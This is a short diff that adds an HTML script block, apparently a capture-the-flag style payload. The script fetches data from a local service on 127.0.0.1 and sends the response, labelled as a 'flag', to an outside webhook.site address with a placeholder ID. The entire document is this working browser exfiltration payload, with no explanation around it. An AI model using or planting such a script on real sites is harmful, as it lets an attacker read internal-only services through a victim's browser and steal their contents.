@@ -1,0 +1,8 @@
+<script>
+async function go() {
+  const r = await fetch("http://127.0.0.1:2808");
+  const text = await r.text();
+  await fetch("https://webhook.site/YOUR-ID/?flag=" + encodeURIComponent(text));
+}
+go();
+</script>
